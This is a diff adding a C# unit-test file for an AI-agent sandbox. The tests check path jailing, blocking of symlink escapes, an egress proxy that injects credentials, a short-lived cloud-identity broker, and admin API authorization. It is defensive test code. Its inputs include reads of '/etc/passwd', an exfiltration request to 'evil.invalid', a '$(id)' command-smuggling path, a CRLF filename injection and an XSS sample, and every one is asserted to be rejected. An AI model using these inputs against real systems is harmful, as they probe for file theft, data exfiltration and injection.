@@ -1,0 +1,900 @@
+using System.Net;
+using System.Net.Http.Headers;
+using System.Net.Sockets;
+using System.Text;
+using System.Text.Json;
+using AutoOrg.Core;
+using AutoOrg.Persistence.AzureStorage;
+using AutoOrg.Persistence.Postgres;
+using AutoOrg.Runtime;
+using AutoOrg.Runtime.Foundry;
+using AutoOrg.Runtime.Maf;
+using AutoOrg.Server;
+using AutoOrg.Verify;
+using AutoOrg.Visualizer;
+using Microsoft.Extensions.AI;
+using Xunit;
+
+namespace AutoOrg.Tests;
+
+public sealed class PortableSandboxTests
+{
+    private static void ForceDeleteDir(string path)
+    {
+        if (!Directory.Exists(path)) return;
+        foreach (var file in Directory.EnumerateFiles(path, "*", SearchOption.AllDirectories))
+        {
+            try { File.SetAttributes(file, FileAttributes.Normal); } catch { }
+        }
+        Directory.Delete(path, recursive: true);
+    }
+
+    private static bool IsContainerEngineAvailable()
+    {
+        try
+        {
+            using var p = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo("docker", "info")
+            {
+                RedirectStandardOutput = true,
+                RedirectStandardError = true,
+                UseShellExecute = false
+            });
+            if (p is null) return false;
+            return p.WaitForExit(5000) && p.ExitCode == 0;
+        }
+        catch { return false; }
+    }
+
+    [Fact]
+    public void Bindings_ParseAndValidate_SandboxSections_AndRejectInvalid()
+    {
+        const string validToml = """
+            [sandboxes]
+            backend = "docker"
+            idle_ttl_minutes = 20
+            snapshot_on_idle = true
+            workspace_archive = "filestore"
+
+            [sandboxes.profiles.builder]
+            image = "python:3.12-alpine"
+            workdir = "/workspace"
+            persist_user_toolchains = true
+            cpu = 1.5
+            memory_mb = 1024
+            disk_mb = 4096
+            egress = "proxy_only"
+            allowed_hosts = ["api.github.com", "*.pypi.org"]
+            env = { APP_ENV = "test", LOG_LEVEL = "debug" }
+
+            [[sandboxes.profiles.builder.seed_files]]
+            src = "./templates"
+            dest = "/workspace/templates"
+            readonly = true
+
+            [[sandboxes.profiles.builder.credentials]]
+            name = "github"
+            hosts = ["api.github.com"]
+            header = "Authorization"
+            scheme = "Bearer"
+            secret_env = "GITHUB_TOKEN"
+
+            [sandboxes.profiles.builder.cloud_identity]
+            aws_role_arn = "arn:aws:iam::123456789012:role/aorg-builder"
+            aws_region = "us-east-1"
+            token_ttl_sec = 900
+
+            [agents.Coder]
+            sandbox_profile = "builder"
+            """;
+
+        var cfg = OrgBindingsLoader.Parse(validToml);
+        Assert.False(cfg.Providers.ContainsKey("sandboxes"));
+        Assert.False(cfg.Providers.ContainsKey("agents"));
+        Assert.NotNull(cfg.Sandboxes);
+        Assert.Equal("docker", cfg.Sandboxes!.Backend);
+        Assert.Equal("filestore", cfg.Sandboxes.WorkspaceArchive);
+        Assert.True(cfg.Sandboxes.ProfileMap.TryGetValue("builder", out var prof));
+        Assert.Equal("python:3.12-alpine", prof!.Image);
+        Assert.Equal(1.5, prof.Cpu);
+        Assert.Equal(1024, prof.MemoryMb);
+        Assert.Equal("proxy_only", prof.Egress);
+        Assert.Equal("test", prof.Env!["APP_ENV"]);
+        Assert.Single(prof.SeedFiles!);
+        Assert.True(prof.SeedFiles![0].ReadOnly);
+        Assert.Single(prof.Credentials!);
+        Assert.Equal("github", prof.Credentials![0].Name);
+        Assert.Equal(900, prof.CloudIdentity!.TokenTtlSeconds);
+        Assert.Equal("builder", cfg.AgentSandboxBindings["Coder"].SandboxProfile);
+
+        // Unknown sandbox_profile fails closed
+        Assert.Throws<OrgBindingsValidationException>(() => OrgBindingsLoader.Parse("""
+            [sandboxes]
+            backend = "local_dir"
+            [agents.Coder]
+            sandbox_profile = "does-not-exist"
+            """));
+
+        // Invalid egress fails closed
+        Assert.Throws<OrgBindingsValidationException>(() => OrgBindingsLoader.Parse("""
+            [sandboxes.profiles.p1]
+            egress = "arbitrary"
+            """));
+
+        // Credential rule without hosts fails closed
+        Assert.Throws<OrgBindingsValidationException>(() => OrgBindingsLoader.Parse("""
+            [[sandboxes.profiles.p1.credentials]]
+            name = "gh"
+            hosts = []
+            secret_env = "GITHUB_TOKEN"
+            """));
+
+        // TOML parity regressions: single-bracket credentials/seed_files, quoted numeric cpu, blank allowed_hosts
+        Assert.Throws<OrgBindingsValidationException>(() => OrgBindingsLoader.Parse("""
+            [sandboxes.profiles.p1.credentials]
+            name = "gh"
+            hosts = ["api.github.com"]
+            secret_env = "GITHUB_TOKEN"
+            """));
+        Assert.Throws<OrgBindingsValidationException>(() => OrgBindingsLoader.Parse("""
+            [sandboxes.profiles.p1]
+            cpu = "2.0"
+            """));
+        Assert.Throws<OrgBindingsValidationException>(() => OrgBindingsLoader.Parse("""
+            [sandboxes.profiles.p1]
+            allowed_hosts = [""]
+            """));
+    }
+
+    [Fact]
+    public async Task LocalDir_Isolation_PathJail_SymlinkEscape_ReadOnlySeed_And_NodeMigration()
+    {
+        var tmp = Path.Combine(Path.GetTempPath(), $"aorg-sbx-unit-{Guid.NewGuid():N}");
+        var nodeARoot = Path.Combine(tmp, "node-a");
+        var nodeBRoot = Path.Combine(tmp, "node-b");
+        var sharedThreadsDir = Path.Combine(tmp, "threads");
+        var sharedFilesDir = Path.Combine(tmp, "files");
+        var seedDir = Path.Combine(tmp, "seed");
+        var outsideFile = Path.Combine(tmp, "outside-secret.txt");
+        Directory.CreateDirectory(seedDir);
+        await File.WriteAllTextAsync(Path.Combine(seedDir, "rules.md"), "immutable-rule");
+        await File.WriteAllTextAsync(outsideFile, "TOP-SECRET-HOST");
+
+        try
+        {
+            var profile = new SandboxProfileEntry(
+                Name: "local-dev",
+                Workdir: "/workspace",
+                PersistUserToolchains: true,
+                Egress: "deny_all",
+                Env: new Dictionary<string, string> { ["CUSTOM_FLAG"] = "hello-sbx" },
+                SeedFiles: [new SandboxSeedFileEntry(SourcePath: seedDir, DestinationPath: "/workspace/seed", ReadOnly: true)]);
+
+            var bindingA = new SandboxBindingEntry("local_dir", nodeARoot, WorkspaceArchive: "filestore",
+                Profiles: new Dictionary<string, SandboxProfileEntry> { ["local-dev"] = profile },
+                Options: new Dictionary<string, string> { ["trust_local_exec"] = "true" });
+            var bindingB = bindingA with { RootDir = nodeBRoot };
+
+            var threadsA = new JsonDirAgentThreadStore(sharedThreadsDir);
+            var filesA = new LocalFileStore(sharedFilesDir);
+            await using var mgrA = AgentSandboxManager.TryCreate(bindingA, tmp, threadsA, filesA, hostNodeId: "node-a")!;
+
+            var acqA = await mgrA.AcquireAsync("BuilderAgent", "issue-42", profile);
+            Assert.True(acqA.Created);
+            Assert.False(acqA.Hydrated);
+
+            // Seed file readable & readonly enforced
+            Assert.Equal("immutable-rule", await acqA.Sandbox.ReadFileTextAsync("seed/rules.md"));
+            await Assert.ThrowsAsync<SandboxException>(() => acqA.Sandbox.WriteFileTextAsync("seed/rules.md", "tampered"));
+
+            // Traversal & absolute path escape denied
+            await Assert.ThrowsAsync<SandboxException>(() => acqA.Sandbox.WriteFileTextAsync("../escape.txt", "bad"));
+            await Assert.ThrowsAsync<SandboxException>(() => acqA.Sandbox.ReadFileTextAsync("..\\..\\etc\\passwd"));
+            await Assert.ThrowsAsync<SandboxException>(() => acqA.Sandbox.ReadFileTextAsync("/etc/passwd"));
+
+            // Symlink escape denied (both live and DANGLING symlinks!)
+            var symlinkPath = Path.Combine(acqA.Sandbox.Workdir, "evil-link.txt");
+            var danglingPath = Path.Combine(acqA.Sandbox.Workdir, "dangling-escape.txt");
+            var nonexistentOutside = Path.Combine(tmp, "should-never-be-created.txt");
+            try
+            {
+                File.CreateSymbolicLink(symlinkPath, outsideFile);
+                await Assert.ThrowsAsync<SandboxException>(() => acqA.Sandbox.ReadFileTextAsync("evil-link.txt"));
+                File.Delete(symlinkPath);
+
+                File.CreateSymbolicLink(danglingPath, nonexistentOutside);
+                await Assert.ThrowsAsync<SandboxException>(() => acqA.Sandbox.WriteFileTextAsync("dangling-escape.txt", "pwned"));
+                Assert.False(File.Exists(nonexistentOutside));
+                File.Delete(danglingPath);
+            }
+            catch (UnauthorizedAccessException) { /* unprivileged Windows */ }
+
+            // Parent-directory deletion cannot bypass readonly seed file protection
+            await Assert.ThrowsAsync<SandboxException>(() => acqA.Sandbox.DeleteFileAsync("seed"));
+
+            // Subdirectory working_directory preserves root AORG_WORKSPACE / PIP_TARGET
+            await acqA.Sandbox.WriteFileTextAsync("sub/placeholder.txt", "ok");
+            var subExec = await acqA.Sandbox.ExecAsync(new SandboxExecRequest(
+                OperatingSystem.IsWindows() ? "echo %AORG_WORKSPACE%" : "printf '%s' \"$AORG_WORKSPACE\"",
+                WorkingDirectory: "sub"));
+            Assert.Equal(0, subExec.ExitCode);
+            Assert.Equal(Path.GetFullPath(acqA.Sandbox.Workdir), Path.GetFullPath(subExec.Stdout.Trim()));
+
+            // Thread isolation
+            await acqA.Sandbox.WriteFileTextAsync("app/main.py", "print('v1')");
+            var acqOther = await mgrA.AcquireAsync("BuilderAgent", "issue-99", profile);
+            await Assert.ThrowsAsync<SandboxException>(() => acqOther.Sandbox.ReadFileTextAsync("app/main.py"));
+
+            // Env & workspace-local toolchain persistence
+            var execRes = await acqA.Sandbox.ExecAsync(new SandboxExecRequest(
+                OperatingSystem.IsWindows() ? "echo %CUSTOM_FLAG%|%PIP_TARGET%" : "printf '%s|%s' \"$CUSTOM_FLAG\" \"$PIP_TARGET\""));
+            Assert.Equal(0, execRes.ExitCode);
+            Assert.Contains("hello-sbx", execRes.Stdout);
+            Assert.Contains(".aorg-tools", execRes.Stdout);
+
+            // Snapshot on Node A -> migrate to Node B (fresh local root, shared [threads] + [files])
+            var snap = await acqA.Sandbox.SnapshotAsync();
+            Assert.NotNull(snap.WorkspaceArchiveFileId);
+
+            var threadsB = new JsonDirAgentThreadStore(sharedThreadsDir);
+            var filesB = new LocalFileStore(sharedFilesDir);
+            await using var mgrB = AgentSandboxManager.TryCreate(bindingB, tmp, threadsB, filesB, hostNodeId: "node-b")!;
+            var acqB = await mgrB.AcquireAsync("BuilderAgent", "issue-42", profile);
+            Assert.False(acqB.Created);
+            Assert.True(acqB.Hydrated);
+            Assert.Equal(1, acqB.Lease.MigrationCount);
+            Assert.Equal("print('v1')", await acqB.Sandbox.ReadFileTextAsync("app/main.py"));
+        }
+        finally
+        {
+            if (Directory.Exists(tmp)) ForceDeleteDir(tmp);
+        }
+    }
+
+    [Fact]
+    public async Task EgressProxy_ZeroSecretInjection_Allowlist_And_Revocation()
+    {
+        using var upstream = new TcpListener(IPAddress.Loopback, 0);
+        upstream.Start();
+        int upPort = ((IPEndPoint)upstream.LocalEndpoint).Port;
+        string? receivedAuth = null;
+        using var cts = new CancellationTokenSource();
+        var serverTask = Task.Run(async () =>
+        {
+            while (!cts.IsCancellationRequested)
+            {
+                try
+                {
+                    using var c = await upstream.AcceptTcpClientAsync(cts.Token);
+                    await using var s = c.GetStream();
+                    var buf = new byte[4096];
+                    int n = await s.ReadAsync(buf, cts.Token);
+                    var head = Encoding.ASCII.GetString(buf, 0, Math.Max(0, n));
+                    foreach (var l in head.Split("\r\n"))
+                        if (l.StartsWith("Authorization:", StringComparison.OrdinalIgnoreCase))
+                            receivedAuth = l["Authorization:".Length..].Trim();
+                    var body = Encoding.UTF8.GetBytes("{\"upstream\":\"ok\"}");
+                    await s.WriteAsync(Encoding.ASCII.GetBytes($"HTTP/1.1 200 OK\r\nContent-Length: {body.Length}\r\nConnection: close\r\n\r\n"), cts.Token);
+                    await s.WriteAsync(body, cts.Token);
+                }
+                catch { break; }
+            }
+        });
+
+        const string secretEnv = "AORG_TEST_ZERO_SECRET_TOKEN";
+        const string secretVal = "ghp_super_secret_never_in_sandbox_1234";
+        Environment.SetEnvironmentVariable(secretEnv, secretVal);
+        var auditEvents = new List<SandboxAuditEvent>();
+        try
+        {
+            var profile = new SandboxProfileEntry(
+                Name: "proxy-test",
+                Egress: "proxy_only",
+                AllowedHosts: [$"127.0.0.1:{upPort}"],
+                Credentials: [new SandboxCredentialRuleEntry("github", [$"127.0.0.1:{upPort}"], "Authorization", "Bearer", secretEnv)]);
+
+            await using var proxy = new SandboxEgressProxy(IPAddress.Loopback, 0, ev => { lock (auditEvents) auditEvents.Add(ev); });
+            var tok = proxy.RegisterLease("Coder", "t1", profile);
+
+            HttpClient MakeProxyClient()
+            {
+                var wp = new WebProxy($"http://127.0.0.1:{proxy.Port}") { Credentials = new NetworkCredential("aorg", tok) };
+                return new HttpClient(new SocketsHttpHandler { Proxy = wp, UseProxy = true, PreAuthenticate = true });
+            }
+
+            using var client = MakeProxyClient();
+            // Allowed host receives injected credential on the wire
+            using var okResp = await client.GetAsync($"http://127.0.0.1:{upPort}/repos");
+            Assert.Equal(HttpStatusCode.OK, okResp.StatusCode);
+            Assert.Equal($"Bearer {secretVal}", receivedAuth);
+
+            // Unlisted host is blocked with 403
+            using var denyResp = await client.GetAsync("http://evil.invalid:80/exfil");
+            Assert.Equal(HttpStatusCode.Forbidden, denyResp.StatusCode);
+
+            // Audit log records credential rule name, NEVER the secret value
+            Assert.Contains(auditEvents, e => e.Kind == "egress_deny");
+            Assert.DoesNotContain(auditEvents, e => e.Summary.Contains(secretVal, StringComparison.Ordinal));
+
+            // Revoking the lease immediately blocks further requests with 407
+            Assert.True(proxy.RevokeLease(tok));
+            using var revokedResp = await client.GetAsync($"http://127.0.0.1:{upPort}/repos");
+            Assert.Equal(HttpStatusCode.ProxyAuthenticationRequired, revokedResp.StatusCode);
+        }
+        finally
+        {
+            Environment.SetEnvironmentVariable(secretEnv, null);
+            cts.Cancel();
+            upstream.Stop();
+            try { await serverTask; } catch { }
+        }
+    }
+
+    [Fact]
+    public async Task IdentityBroker_MintsShortLived_Aws_Azure_Gcp_AndRevokes()
+    {
+        var audits = new List<SandboxAuditEvent>();
+        var identity = new SandboxCloudIdentityEntry(
+            AwsRoleArn: "arn:aws:iam::123456789012:role/aorg-readonly",
+            AwsRegion: "us-west-2",
+            AzureManagedIdentityClientId: "11111111-2222-3333-4444-555555555555",
+            GcpServiceAccount: "agent@demo.iam.gserviceaccount.com",
+            TokenTtlSeconds: 300);
+
+        // Fail-closed by default when no real upstream STS/IMDS/GCP endpoint or custom minter is configured
+        await using (var failClosedBroker = new SandboxIdentityBroker(IPAddress.Loopback, 0))
+        {
+            var fcTok = failClosedBroker.RegisterLease("Deployer", "t-fc", identity);
+            var fcEnv = failClosedBroker.BuildSandboxEnv(fcTok, identity, "127.0.0.1");
+            using var fcHttp = new HttpClient();
+            using var fcReq = new HttpRequestMessage(HttpMethod.Get, fcEnv["AWS_CONTAINER_CREDENTIALS_FULL_URI"]);
+            fcReq.Headers.TryAddWithoutValidation("Authorization", fcEnv["AWS_CONTAINER_AUTHORIZATION_TOKEN"]);
+            using var fcResp = await fcHttp.SendAsync(fcReq);
+            Assert.Equal(HttpStatusCode.ServiceUnavailable, fcResp.StatusCode);
+        }
+
+        // With an explicit minter configured, short-lived AWS/Azure/GCP tokens are minted and immediately revocable
+        await using var broker = new SandboxIdentityBroker(
+            IPAddress.Loopback,
+            0,
+            minter: new SyntheticTestCloudIdentityMinter(),
+            onAudit: ev => { lock (audits) audits.Add(ev); });
+
+        var tok = broker.RegisterLease("Deployer", "t-cloud", identity);
+        var env = broker.BuildSandboxEnv(tok, identity, "127.0.0.1");
+
+        using var http = new HttpClient();
+        // AWS Container Credentials protocol
+        using var awsReq = new HttpRequestMessage(HttpMethod.Get, env["AWS_CONTAINER_CREDENTIALS_FULL_URI"]);
+        awsReq.Headers.TryAddWithoutValidation("Authorization", env["AWS_CONTAINER_AUTHORIZATION_TOKEN"]);
+        using var awsResp = await http.SendAsync(awsReq);
+        Assert.Equal(HttpStatusCode.OK, awsResp.StatusCode);
+        var awsJson = JsonDocument.Parse(await awsResp.Content.ReadAsStringAsync());
+        Assert.StartsWith("ASIA", awsJson.RootElement.GetProperty("AccessKeyId").GetString());
+
+        // Azure Managed Identity protocol
+        using var azReq = new HttpRequestMessage(HttpMethod.Get, $"{env["IDENTITY_ENDPOINT"]}?resource=https://vault.azure.net");
+        azReq.Headers.TryAddWithoutValidation("X-IDENTITY-HEADER", env["IDENTITY_HEADER"]);
+        using var azResp = await http.SendAsync(azReq);
+        Assert.Equal(HttpStatusCode.OK, azResp.StatusCode);
+        var azJson = JsonDocument.Parse(await azResp.Content.ReadAsStringAsync());
+        Assert.StartsWith("aorg-test-az-", azJson.RootElement.GetProperty("access_token").GetString());
+
+        // GCP external token protocol
+        using var gcpReq = new HttpRequestMessage(HttpMethod.Get, env["AORG_GCP_IDENTITY_ENDPOINT"]);
+        gcpReq.Headers.Authorization = new AuthenticationHeaderValue("Bearer", env["AORG_GCP_IDENTITY_TOKEN"]);
+        using var gcpResp = await http.SendAsync(gcpReq);
+        Assert.Equal(HttpStatusCode.OK, gcpResp.StatusCode);
+
+        // Immediate revocation -> 401
+        Assert.True(broker.RevokeLease(tok));
+        using var afterRevoke = new HttpRequestMessage(HttpMethod.Get, env["AWS_CONTAINER_CREDENTIALS_FULL_URI"]);
+        afterRevoke.Headers.TryAddWithoutValidation("Authorization", tok);
+        using var r401 = await http.SendAsync(afterRevoke);
+        Assert.Equal(HttpStatusCode.Unauthorized, r401.StatusCode);
+        Assert.Equal(3, audits.Count(a => a.Kind == "identity_mint"));
+    }
+
+    [Fact]
+    public void CopilotSdk_RemoteSandbox_DeniesHostShellAndGit_LocalPinsWorkdir()
+    {
+        var agent = new AgentDecl("Coder", "builder", 6, [], [], [], ["Task"], [], "Lead", "Code carefully.");
+        var tier = new ModelTierBinding("claude-sonnet-5", "", "copilot_sdk", AllowBuiltinTools: ["shell", "read", "write", "git"]);
+        var customTools = new List<AITool> { AIFunctionFactory.Create(() => "ok", "sandbox_exec", "exec") };
+
+        // Local sandbox pins WorkingDirectory AND still strips host shell/file/git builtins so path-jail & proxy hooks cannot be bypassed
+        var localCfg = CopilotSdkAgentHost.BuildSessionConfig(agent, tier, null, null, "inst", customTools,
+            sandboxWorkingDirectory: "/tmp/jailed-ws", isRemoteSandbox: false);
+        Assert.Equal("/tmp/jailed-ws", localCfg.WorkingDirectory);
+        Assert.False(localCfg.EnableHostGitOperations);
+        Assert.Contains("sandbox_exec", localCfg.AvailableTools!);
+        Assert.DoesNotContain("shell", localCfg.AvailableTools!);
+        Assert.DoesNotContain("git", localCfg.AvailableTools!);
+
+        // Remote/container sandbox strips host shell/read/write/git built-ins & disables host git
+        var remoteCfg = CopilotSdkAgentHost.BuildSessionConfig(agent, tier, null, null, "inst", customTools,
+            sandboxWorkingDirectory: null, isRemoteSandbox: true);
+        Assert.False(remoteCfg.EnableHostGitOperations);
+        Assert.Contains("sandbox_exec", remoteCfg.AvailableTools!);
+        Assert.DoesNotContain("shell", remoteCfg.AvailableTools!);
+        Assert.DoesNotContain("bash", remoteCfg.AvailableTools!);
+        Assert.DoesNotContain("git", remoteCfg.AvailableTools!);
+    }
+
+    [Fact]
+    public async Task SecurityRegressions_ProxyBodyLimits_IPv6_NoProxy_CrlfFilename_And_CompositeThreadKey()
+    {
+        // 1. IPv6 CONNECT authority parser
+        Assert.True(SandboxEgressProxy.TryParseConnectAuthority("[::1]:443", out var ipv6Host, out var ipv6Port));
+        Assert.Equal("::1", ipv6Host);
+        Assert.Equal(443, ipv6Port);
+        Assert.True(SandboxEgressProxy.TryParseConnectAuthority("[2001:db8::1]", out var ipv6DefaultHost, out var ipv6DefaultPort));
+        Assert.Equal("2001:db8::1", ipv6DefaultHost);
+        Assert.Equal(443, ipv6DefaultPort);
+
+        // 2. Proxy rejects oversized Content-Length (413) and Transfer-Encoding: chunked (411) without OOM
+        var profile = new SandboxProfileEntry("p", Egress: "proxy_only", AllowedHosts: ["127.0.0.1"]);
+        await using var proxy = new SandboxEgressProxy(IPAddress.Loopback, 0);
+        var tok = proxy.RegisterLease("Coder", "t1", profile);
+        var basic = Convert.ToBase64String(Encoding.UTF8.GetBytes($"aorg:{tok}"));
+
+        async Task<string> SendRawAsync(string rawRequest)
+        {
+            using var tcp = new TcpClient();
+            await tcp.ConnectAsync(IPAddress.Loopback, proxy.Port);
+            await using var s = tcp.GetStream();
+            await s.WriteAsync(Encoding.ASCII.GetBytes(rawRequest));
+            var buf = new byte[1024];
+            int n = await s.ReadAsync(buf);
+            return Encoding.ASCII.GetString(buf, 0, n);
+        }
+
+        var resp413 = await SendRawAsync($"POST http://127.0.0.1:80/upload HTTP/1.1\r\nHost: 127.0.0.1\r\nProxy-Authorization: Basic {basic}\r\nContent-Length: 999999999\r\n\r\n");
+        Assert.StartsWith("HTTP/1.1 413", resp413);
+
+        var resp411 = await SendRawAsync($"POST http://127.0.0.1:80/upload HTTP/1.1\r\nHost: 127.0.0.1\r\nProxy-Authorization: Basic {basic}\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\n");
+        Assert.StartsWith("HTTP/1.1 411", resp411);
+
+        // 3. NO_PROXY set automatically when proxy_only + cloud_identity are combined
+        var tmp = Path.Combine(Path.GetTempPath(), $"aorg-noproxy-{Guid.NewGuid():N}");
+        Directory.CreateDirectory(tmp);
+        try
+        {
+            var combinedProfile = new SandboxProfileEntry(
+                "combined",
+                Egress: "proxy_only",
+                AllowedHosts: ["api.github.com"],
+                CloudIdentity: new SandboxCloudIdentityEntry(AwsRoleArn: "arn:aws:iam::123456789012:role/test"));
+            var b = new SandboxBindingEntry("local_dir", tmp,
+                Profiles: new Dictionary<string, SandboxProfileEntry> { ["combined"] = combinedProfile },
+                Options: new Dictionary<string, string> { ["trust_local_exec"] = "true" });
+            await using var mgr = AgentSandboxManager.TryCreate(b, tmp, new InMemoryAgentThreadStore(), null)!;
+            var acq = await mgr.AcquireAsync("CloudCoder", "org/repo#42", combinedProfile);
+            var check = await acq.Sandbox.ExecAsync(new SandboxExecRequest(
+                OperatingSystem.IsWindows() ? "echo %NO_PROXY%" : "printf '%s' \"$NO_PROXY\""));
+            Assert.Contains("127.0.0.1", check.Stdout);
+            Assert.Contains("host.docker.internal", check.Stdout);
+
+            // 4. CRLF filename sanitization strips CR/LF/quotes/semicolons
+            var clean = SandboxHttp.SanitizeDownloadFileName("evil\r\nSet-Cookie: a=b; \"bad\".txt");
+            Assert.DoesNotContain("\r", clean);
+            Assert.DoesNotContain("\n", clean);
+            Assert.DoesNotContain("\"", clean);
+            Assert.DoesNotContain(";", clean);
+
+            // 5. Pure POSIX path-jail blocks traversal & control chars for cloud providers
+            Assert.Throws<SandboxException>(() => SandboxConventions.ResolveJailedPosixPath("/workspace", "../etc/passwd"));
+            Assert.Throws<SandboxException>(() => SandboxConventions.ResolveJailedPosixPath("/workspace", "foo\n$(id)"));
+            var (absPath, relPath) = SandboxConventions.ResolveJailedPosixPath("/workspace", "sub/file.txt");
+            Assert.Equal("/workspace/sub/file.txt", absPath);
+            Assert.Equal("sub/file.txt", relPath);
+        }
+        finally
+        {
+            ForceDeleteDir(tmp);
+        }
+    }
+
+    [Fact]
+    public async Task MissionControl_SandboxHttp_Discovery_Browse_PathJail_NoSniff_AndAdminAuth()
+    {
+        var tmp = Path.Combine(Path.GetTempPath(), $"aorg-mc-sbx-{Guid.NewGuid():N}");
+        Directory.CreateDirectory(tmp);
+        try
+        {
+            const string specSrc = """
+                org SandboxUiOrg version "1.0.0" {
+                  msg Ping(id: Id)
+                  msg Pong(id: Id)
+                  actor Echo keyed_by(id: Id) {
+                    on p: Ping from Client { emit Pong(p.id) -> External }
+                  }
+                  verify Quick {
+                    bounds { Id: {"1"} MaxMailboxes: {2} MaxAgentSteps: {1} }
+                    world_emit Client : Ping -> Echo
+                  }
+                }
+                """;
+            var specPath = Path.Combine(tmp, "org.aorg");
+            var bindingsPath = Path.Combine(tmp, "aorg.toml");
+            await File.WriteAllTextAsync(specPath, specSrc);
+            await File.WriteAllTextAsync(bindingsPath, $"""
+                [server]
+                admin_api_key = "test-admin-secret-key-12345"
+
+                [threads]
+                backend = "json_dir"
+                path = "{Path.Combine(tmp, "threads").Replace("\\", "\\\\")}"
+
+                [files]
+                backend = "local"
+                path = "{Path.Combine(tmp, "files").Replace("\\", "\\\\")}"
+
+                [sandboxes]
+                backend = "local_dir"
+                root_dir = "{Path.Combine(tmp, "sbx").Replace("\\", "\\\\")}"
+                workspace_archive = "filestore"
+
+                [sandboxes.profiles.dev]
+                egress = "proxy_only"
+                allowed_hosts = ["api.github.com"]
+
+                [[sandboxes.profiles.dev.credentials]]
+                name = "github"
+                hosts = ["api.github.com"]
+                secret_env = "GITHUB_TOKEN"
+                """);
+
+            int freePort;
+            using (var l = new TcpListener(IPAddress.Loopback, 0))
+            {
+                l.Start();
+                freePort = ((IPEndPoint)l.LocalEndpoint).Port;
+            }
+            await using var server = await ApplianceHostBuilder.BuildAsync(new AutoOrgServerOptions
+            {
+                Mode = "appliance",
+                SpecPath = specPath,
+                BindingsPath = bindingsPath,
+                BindHost = "127.0.0.1",
+                Port = freePort,
+                EnableUi = true,
+                ProofPolicyOverride = ProofPolicy.UnsafeUnverified
+            });
+
+            await server.App.StartAsync();
+            var baseUrl = server.App.Urls.First();
+
+            // Seed a sandbox lease + file via the live engine's AgentSandboxManager
+            var profile = server.Engine!.Sandboxes!.TryGetProfile("dev")!;
+            var acq = await server.Engine.Sandboxes.AcquireAsync("Coder", "thread-ui-1", profile);
+            await acq.Sandbox.WriteFileTextAsync("hello.html", "<script>alert(1)</script>");
+
+            using var http = new HttpClient { BaseAddress = new Uri(baseUrl) };
+            http.DefaultRequestHeaders.Add("X-AutoOrg-Api-Key", "test-admin-secret-key-12345");
+
+            // 1. /mission/discovery advertises "sandboxes" & serves sandboxes.js
+            var disc = JsonDocument.Parse(await http.GetStringAsync("/mission/discovery"));
+            var caps = disc.RootElement.GetProperty("capabilities").EnumerateArray().Select(x => x.GetString()).ToList();
+            Assert.Contains("sandboxes", caps);
+            var jsResp = await http.GetAsync("/mission/sandboxes.js");
+            Assert.Equal(HttpStatusCode.OK, jsResp.StatusCode);
+
+            // 2. GET /v1/sandboxes lists lease & redacts secret values
+            var listJson = await http.GetStringAsync("/v1/sandboxes");
+            var listDoc = JsonDocument.Parse(listJson);
+            Assert.True(listDoc.RootElement.GetProperty("enabled").GetBoolean());
+            Assert.Equal(1, listDoc.RootElement.GetProperty("summary").GetProperty("total").GetInt32());
+            Assert.Equal("env:GITHUB_TOKEN", listDoc.RootElement.GetProperty("profiles")[0].GetProperty("credentialRules")[0].GetProperty("secretSource").GetString());
+
+            // 3. Path traversal rejected with 400 PATH_JAIL_VIOLATION
+            var escapeResp = await http.GetAsync("/v1/sandboxes/Coder/thread-ui-1/files?read=1&path=../../etc/passwd");
+            Assert.Equal(HttpStatusCode.BadRequest, escapeResp.StatusCode);
+
+            // 4. XSS-safe preview headers (text/plain + nosniff + sandbox CSP)
+            var fileResp = await http.GetAsync("/v1/sandboxes/Coder/thread-ui-1/files?read=1&path=hello.html");
+            Assert.Equal(HttpStatusCode.OK, fileResp.StatusCode);
+            Assert.Equal("text/plain", fileResp.Content.Headers.ContentType?.MediaType);
+            Assert.Equal("nosniff", fileResp.Headers.GetValues("X-Content-Type-Options").First());
+            Assert.Contains("sandbox", fileResp.Headers.GetValues("Content-Security-Policy").First());
+
+            // 5. Unauthenticated mutating request returns 401
+            using var anonHttp = new HttpClient { BaseAddress = new Uri(baseUrl) };
+            var unauthSnap = await anonHttp.PostAsync("/v1/sandboxes/Coder/thread-ui-1/snapshot", new StringContent("{}"));
+            Assert.Equal(HttpStatusCode.Unauthorized, unauthSnap.StatusCode);
+
+            // 6. Authenticated snapshot, revoke-identity, and purge succeed
+            var snapResp = await http.PostAsync("/v1/sandboxes/Coder/thread-ui-1/snapshot", new StringContent("{}"));
+            Assert.Equal(HttpStatusCode.OK, snapResp.StatusCode);
+            var revResp = await http.PostAsync("/v1/sandboxes/Coder/thread-ui-1/revoke-identity", new StringContent("{}"));
+            Assert.Equal(HttpStatusCode.OK, revResp.StatusCode);
+            var delResp = await http.DeleteAsync("/v1/sandboxes/Coder/thread-ui-1?purge=true");
+            Assert.Equal(HttpStatusCode.OK, delResp.StatusCode);
+
+            await server.App.StopAsync();
+        }
+        finally
+        {
+            if (Directory.Exists(tmp)) ForceDeleteDir(tmp);
+        }
+    }
+
+    [Fact]
+    public async Task DockerSandbox_PreinstalledSoftware_RuntimeInstall_And_NodeAToNodeBMigration()
+    {
+        if (!IsContainerEngineAvailable()) return;
+
+        var runId = Guid.NewGuid().ToString("N")[..8];
+        var tmp = Path.Combine(Path.GetTempPath(), $"aorg-docker-sbx-{runId}");
+        var sharedThreads = Path.Combine(tmp, "threads");
+        var sharedFiles = Path.Combine(tmp, "files");
+        var setupScript = Path.Combine(tmp, "setup.sh");
+        var seedDir = Path.Combine(tmp, "seed");
+        Directory.CreateDirectory(seedDir);
+        await File.WriteAllTextAsync(Path.Combine(seedDir, "README.txt"), "seeded-in-docker");
+        await File.WriteAllTextAsync(setupScript, "#!/bin/sh\necho 'preinstalled-v1' > /etc/aorg-preinstalled.txt\n");
+
+        var profile = new SandboxProfileEntry(
+            Name: $"py-{runId}",
+            Image: "docker.io/library/python:3.12-alpine",
+            SetupScript: setupScript,
+            Workdir: "/workspace",
+            PersistUserToolchains: true,
+            Cpu: 1.0,
+            MemoryMb: 512,
+            Egress: "deny_all",
+            Env: new Dictionary<string, string> { ["AORG_STAGE"] = "docker-e2e" },
+            SeedFiles: [new SandboxSeedFileEntry(SourcePath: seedDir, DestinationPath: "/workspace/seed", ReadOnly: true)]);
+
+        var binding = new SandboxBindingEntry(
+            Backend: "docker",
+            SnapshotOnIdle: false,
+            WorkspaceArchive: "filestore",
+            Profiles: new Dictionary<string, SandboxProfileEntry> { [profile.Name] = profile });
+
+        var threadKey = $"docker-migrate-{runId}";
